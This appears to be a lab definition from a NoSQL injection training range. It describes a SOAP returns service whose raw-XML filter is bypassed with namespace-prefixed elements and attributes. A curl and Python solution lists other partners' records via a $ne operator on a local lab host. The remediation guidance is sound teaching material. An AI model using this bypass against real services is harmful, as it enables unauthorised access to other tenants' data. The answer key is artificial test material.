@@ -1,0 +1,145 @@
+# SOAP-VH-01: Encoded criteria. Lab data for the NoSQLi Range academy.
+id: SOAP-VH-01
+order: 56
+title: Encoded criteria
+category: soap-api
+technique: operator
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-184
+  - CWE-180
+summary: 'FindReturns sits behind a filter on the raw XML: no "$", no op attribute other than eq or in, no partner criterion, values
+  of 40 characters at most. The partner kit''s mapper reads local names, so a namespace prefix on the element and the attribute passes
+  the filter and still becomes a criterion and an operator.'
+scenario: Carriers list their return authorisations with FindReturns on the partner returns service (Developers page). Criteria are
+  status, raNumber and createdOn, with op="eq" or op="in". After a partner listed another carrier's returns last year, a request filter
+  was put in front of the operation.
+objective: Make FindReturns list return authorisations of other partners.
+application:
+  feature: 'Partner returns service: FindReturns (MongoDB)'
+  route: POST /soap/ReturnsService (SOAPAction urn:nexamart2:returns:2021#FindReturns)
+  vulnerable_parameter: 'criteria (SOAP Body): element and attribute names with a namespace prefix'
+  other_parameters:
+  - wsse:UsernameToken
+  query_context: Spread after the partner scope in return_auths.find({ partner, ...criteria }), after a regular-expression filter on
+    the raw XML
+  start: /developers
+query:
+  vulnerable: 'db.return_auths.find({ partner: "swiftship", ...{ partner: { $ne: "swiftship" } } })'
+  secure: 'db.return_auths.find({ status: { $eq: "open" }, partner: { $eq: "swiftship" } })   // status, raNumber, createdOn only'
+learning_objectives:
+- 'Fingerprint a request filter: which rule fires on which text.'
+- 'Use XML namespaces: a prefixed element or attribute has the same local name.'
+- Find the gap between what a filter reads (raw text) and what the mapper reads (local names).
+prerequisites:
+- SOAP-01 and SOAP-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: FindReturns returned return authorisations of other partners.
+  evidence: The shop reports the ids of the return authorisations it returned; the validator compares them with the other partners'
+    returns.
+reset:
+  procedure: Rebuilds nm2_lab_soapvh01 with new return authorisations. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-VH-01 secure, findReturns)
+  summary: Only the documented criteria, matched by local name and namespace, each a text value with op eq or in; the partner scope
+    is set last with $eq. The raw filter is no longer needed.
+code:
+  region: NM2:SOAP-VH-01
+  vulnerable: services/shop/src/vulnerable/soapvh01-encoded-criteria.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Source: the criteria element of FindReturns.'
+- 'Filter: RAW_RULES test the raw XML for $, op="…" (other than eq or in) after a space, and <partner.'
+- 'Mapper: X.toObject(criteria) keys elements and op attributes by local name: <x:partner x:op="ne"> is { partner: { $ne: … } }.'
+- 'Sink: return_auths.find({ partner: partner.username, ...mapped }).'
+- 'Observed: the return authorisations in the response.'
+root_cause: A filter on the raw request text stands in for typing the values; the mapper that builds the query reads the document differently
+  (namespaces, local names) from the filter.
+remediation:
+- 'Validate the parsed document: allowlisted element names in the expected namespace, text values only.'
+- Set the partner scope after the caller's criteria, with $eq, so no criterion can replace it.
+- Do not let attributes become query operators.
+hints:
+- 'Send an op="ne" and a <partner> criterion: each fault names the rule that fired.'
+- The filter reads the text. The mapper reads element and attribute names. Do they see the same name?
+- 'Declare a namespace prefix and use it on both: <x:partner x:op="ne">swiftship</x:partner>.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The Developers page links the returns service and its WSDL. Define a helper for SOAP 1.1 calls with your
+      partner account, and list your own returns:'
+    code: |-
+      soap() {  # soap <operation> <body XML> [user] [password]: one SOAP 1.1 call to the returns service
+        curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H "SOAPAction: \"urn:nexamart2:returns:2021#$1\"" \
+          --data-binary "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Header><wsse:Security xmlns:wsse=\"http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd\"><wsse:UsernameToken><wsse:Username>${3:-swiftship}</wsse:Username><wsse:Password>${4:-Swiftship-2026}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><$1 xmlns=\"urn:nexamart2:returns:2021\">$2</$1></soap:Body></soap:Envelope>" \
+          http://127.0.0.1:8680/soap/ReturnsService
+      }
+      soap FindReturns '<criteria><status>open</status></criteria>'
+  - text: 'An operator and a partner criterion are refused by the request filter:'
+    code: |-
+      soap FindReturns '<criteria><partner op="ne">swiftship</partner></criteria>'
+      <faultstring>Rejected by the request filter: an operator other than eq or in.</faultstring>
+  - text: 'Put both names in a namespace: the filter no longer sees op= or <partner, and the mapper still reads partner and op:'
+    code: soap FindReturns '<criteria xmlns:x="urn:x"><x:partner x:op="ne">swiftship</x:partner></criteria>'
+  - text: 'ParcelWing''s and Key Accounts'' return authorisations come back and the lab is solved. In the secure build the criterion
+      is refused. The complete solution script:'
+    code: |-
+      # SOAP-VH-01 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      # The raw request filter refuses $, op="ne" and <partner, but the mapper reads local names: a namespace prefix on the
+      # element and the attribute passes the filter and still becomes {"partner": {"$ne": "swiftship"}}, spread after the scope.
+      r = soap("FindReturns", '<criteria xmlns:x="urn:x"><x:partner x:op="ne">swiftship</x:partner></criteria>')
+      rows = re.findall(r"<raNumber>([^<]+)</raNumber>\s*<partner>([^<]+)</partner>", r.text)
+      others = [row for row in rows if row[1] != "swiftship"]
+      print(r.status_code, others)
+      if not others:
+          sys.exit("no other partner's returns: " + r.text[:300])
+database_notes: 'The spread puts the mapped partner after the scope, so { partner: { $ne: "swiftship" } } replaces partner: "swiftship".
+  XML gives one name many spellings: a prefix, a default namespace or character references all reach the same local name.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-VH-01-vulnerable]
